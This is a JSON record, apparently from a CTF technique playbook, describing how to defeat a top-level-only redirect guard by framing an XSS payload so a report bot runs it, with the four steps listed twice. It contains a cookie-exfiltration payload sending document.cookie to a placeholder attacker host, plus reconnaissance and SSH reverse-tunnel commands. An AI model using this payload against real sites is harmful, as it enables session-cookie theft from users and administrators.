@@ -1,0 +1,345 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "http_redirect_source",
+      "description": "Victim page code showing a top-level-only redirect guard (for example window==window.top)",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "bot_endpoint",
+      "description": "Report endpoint that causes a browser bot with target-origin session state to visit attacker URLs",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "exfil_log",
+      "description": "Attacker listener log showing the cookie or privileged response exfiltrated from the target origin",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 5,
+    "max_minutes": 20,
+    "notes": "Single-solve estimate when an XSS payload and report bot already exist."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "learned-technique-reflected-dom-xss-in-404-page-inline-js-via-msg-document-wri",
+  "technique_id": "TECH-97EBB2BC0F5F3AE1",
+  "name": "Report-bot XSS delivery via attacker iframe to bypass a top-level frame-buster",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "xss",
+  "platform": "Generic admin-bot XSS (validated on PwnBox Be Right Back)",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "iframe",
+    "HeadlessChrome",
+    "HTTP cookies",
+    "reverse SSH tunnel"
+  ],
+  "description": "A report endpoint makes an on-call/admin HeadlessChrome bot visit attacker-supplied URLs while holding a target-origin session cookie. If the vulnerable page redirects top-level windows (for example window==window.top to location.replace), host a minimal attacker HTML page with an iframe to the payload URL. The nested frame is not top-level, so the redirect condition is false and the XSS runs in the target origin.",
+  "concept": "Deliver a target-origin XSS payload to a report/admin bot when top-level visits are redirected, then exfiltrate the target-origin cookie to an attacker listener.",
+  "objective": "Deliver a target-origin XSS payload to a report/admin bot when top-level visits are redirected, then exfiltrate the target-origin cookie to an attacker listener.",
+  "prerequisites": [],
+  "indicators": [
+    "report/review endpoint invokes a HeadlessChrome bot with a target session cookie",
+    "victim page contains if(window==window.top) redirect or top-level-only navigation guard",
+    "victim page lacks X-Frame-Options or CSP frame-ancestors blocking remote frames",
+    "free webhook content hosts add CSP frame-src 'none' / script-src 'none'"
+  ],
+  "flag_method": {
+    "method": "Read document.cookie inside the target-origin iframe XSS and send it to an attacker listener via a cross-origin image or fetch; if cookies are HttpOnly, read same-origin privileged responses instead.",
+    "location": "Report bot browser session/cookie for the vulnerable origin",
+    "format": "PREFIX{placeholder_value}"
+  },
+  "lessons_learned": [
+    "A window==window.top redirect is not a frame-buster; an iframe bypasses it because the nested window is not top-level.",
+    "Viewing exploit traffic through a self-hosted reverse tunnel gives full control and reliable request logging without a restrictive CSP.",
+    "Free webhook.site custom responses include script-src 'none' and frame-src 'none' and cannot serve script or iframe attacker pages.",
+    "A cross-origin image beacon still reaches the attacker server even if Chromium ORB blocks the response because its content type is not an image."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter",
+    "license": "project MIT",
+    "retrieved_at": "2026-12-19"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter",
+  "license": "project MIT",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated against the authorized PwnBox Be Right Back bot (HeadlessChrome/151): /report queued the attacker page, the target page loaded in a nested iframe, and document.cookie was exfiltrated to the listener. Raw flag value redacted.",
+    "evidence": "Challenge evidence includes the attacker page, reverse-tunnel server log, and captured exfil request; no live flag or cookie is stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-19T18:34:00.758791+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated against the authorized PwnBox Be Right Back bot (HeadlessChrome/151): /report queued the attacker page, the target page loaded in a nested iframe, and document.cookie was exfiltrated to the listener. Raw flag value redacted. Challenge evidence includes the attacker page, reverse-tunnel server log, and captured exfil request; no live flag or cookie is stored here.",
+  "when": {
+    "signals": [
+      "report endpoint queues a browser visit to an arbitrary URL",
+      "window==window.top redirect blocks direct top-level exploitation",
+      "target-origin cookie is available to JavaScript in a cross-site iframe"
+    ],
+    "services": [],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "confirm-frame-buster",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the top-level-only redirect",
+      "action": "Inspect inline head scripts for window==window.top guards and location.replace calls. Check response headers for X-Frame-Options and CSP frame-ancestors.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -D - 'https://TARGET/' | sed -n '1,30p'; curl -sS 'https://TARGET/' | grep -n -E 'window.top|location.replace'",
+      "commands": [
+        {
+          "shell": "curl -sS -D - 'https://TARGET/' | sed -n '1,30p'; curl -sS 'https://TARGET/' | grep -n -E 'window.top|location.replace'",
+          "description": "",
+          "expected": "Top-level visits redirect, while no header prevents framing the page in an iframe."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Top-level visits redirect, while no header prevents framing the page in an iframe.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If framing is blocked by headers, look for another vulnerability that executes before navigation or use a top-level popup only when no redirect applies.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "local-iframe-verification",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Verify payload execution inside an iframe",
+      "action": "Create a local HTML harness with an iframe pointing at the URL-encoded payload. Use Playwright/Chromium with request logging to confirm the payload sends a beacon from the target origin.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "<iframe src=\"https://TARGET/?msg=<urlencoded-payload>\"></iframe>",
+      "language": "python",
+      "tool": "",
+      "expected": "Listener receives the beacon with location.href on the target origin and window===window.top evaluated as false.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check that the payload is correctly URL-encoded and that your listener returns any HTTP status; Chrome ORB may block reading an image response but the request still reaches the server.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "host-attacker-page",
+      "order": 3,
+      "phase": "delivery",
+      "title": "Host CSP-free attacker HTML with the iframe",
+      "action": "Serve an attacker page with an iframe to the payload URL. Use a CSP-free host such as an SSH reverse tunnel or a raw HTML endpoint; do not use free webhook.site custom responses because they add CSP frame-src 'none' and script-src 'none'.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ssh -T -o StrictHostKeyChecking=no -R 80:localhost:8080 nokey@localhost.run",
+      "commands": [
+        {
+          "shell": "ssh -T -o StrictHostKeyChecking=no -R 80:localhost:8080 nokey@localhost.run",
+          "description": "",
+          "expected": "A public HTTPS URL serves attacker HTML whose iframe can load the target."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A public HTTPS URL serves attacker HTML whose iframe can load the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use another CSP-free HTML host (for example httpbun.com/base64) and serve only request-capture endpoints on webhook.site.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger-bot-and-exfiltrate",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Trigger the report bot and capture document.cookie",
+      "action": "Submit the attacker page URL to the report endpoint. In the iframe payload, build a cross-origin Image request containing encodeURIComponent(document.cookie), then inspect the attacker server log for the bot HeadlessChrome request.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "POST /report url=https://ATTACKER_HOST/page\npayload inside target iframe: new Image().src='https://ATTACKER_HOST/leak?d='+encodeURIComponent(document.cookie)",
+      "language": "python",
+      "tool": "",
+      "expected": "Attacker server logs the bot's target-origin cookie within seconds of the report request.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the cookie is empty, verify the bot's cookie SameSite/domain attributes; if HttpOnly, use the XSS to call same-origin endpoints and exfiltrate their responses instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "confirm-frame-buster",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the top-level-only redirect",
+      "action": "Inspect inline head scripts for window==window.top guards and location.replace calls. Check response headers for X-Frame-Options and CSP frame-ancestors.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -D - 'https://TARGET/' | sed -n '1,30p'; curl -sS 'https://TARGET/' | grep -n -E 'window.top|location.replace'",
+      "commands": [
+        {
+          "shell": "curl -sS -D - 'https://TARGET/' | sed -n '1,30p'; curl -sS 'https://TARGET/' | grep -n -E 'window.top|location.replace'",
+          "description": "",
+          "expected": "Top-level visits redirect, while no header prevents framing the page in an iframe."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Top-level visits redirect, while no header prevents framing the page in an iframe.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If framing is blocked by headers, look for another vulnerability that executes before navigation or use a top-level popup only when no redirect applies.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "local-iframe-verification",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Verify payload execution inside an iframe",
+      "action": "Create a local HTML harness with an iframe pointing at the URL-encoded payload. Use Playwright/Chromium with request logging to confirm the payload sends a beacon from the target origin.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "<iframe src=\"https://TARGET/?msg=<urlencoded-payload>\"></iframe>",
+      "language": "python",
+      "tool": "",
+      "expected": "Listener receives the beacon with location.href on the target origin and window===window.top evaluated as false.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check that the payload is correctly URL-encoded and that your listener returns any HTTP status; Chrome ORB may block reading an image response but the request still reaches the server.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "host-attacker-page",
+      "order": 3,
+      "phase": "delivery",
+      "title": "Host CSP-free attacker HTML with the iframe",
+      "action": "Serve an attacker page with an iframe to the payload URL. Use a CSP-free host such as an SSH reverse tunnel or a raw HTML endpoint; do not use free webhook.site custom responses because they add CSP frame-src 'none' and script-src 'none'.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ssh -T -o StrictHostKeyChecking=no -R 80:localhost:8080 nokey@localhost.run",
+      "commands": [
+        {
+          "shell": "ssh -T -o StrictHostKeyChecking=no -R 80:localhost:8080 nokey@localhost.run",
+          "description": "",
+          "expected": "A public HTTPS URL serves attacker HTML whose iframe can load the target."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A public HTTPS URL serves attacker HTML whose iframe can load the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use another CSP-free HTML host (for example httpbun.com/base64) and serve only request-capture endpoints on webhook.site.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger-bot-and-exfiltrate",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Trigger the report bot and capture document.cookie",
+      "action": "Submit the attacker page URL to the report endpoint. In the iframe payload, build a cross-origin Image request containing encodeURIComponent(document.cookie), then inspect the attacker server log for the bot HeadlessChrome request.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "POST /report url=https://ATTACKER_HOST/page\npayload inside target iframe: new Image().src='https://ATTACKER_HOST/leak?d='+encodeURIComponent(document.cookie)",
+      "language": "python",
+      "tool": "",
+      "expected": "Attacker server logs the bot's target-origin cookie within seconds of the report request.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the cookie is empty, verify the bot's cookie SameSite/domain attributes; if HttpOnly, use the XSS to call same-origin endpoints and exfiltrate their responses instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python3 http.server",
+    "localhost.run or pinggy SSH tunnel",
+    "Playwright/Chromium",
+    "curl"
+  ],
+  "playbook_type": "technique",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-19T18:32:48.895023+00:00",
+  "updated_at": "2026-12-19T18:34:07.694337+00:00"
+}
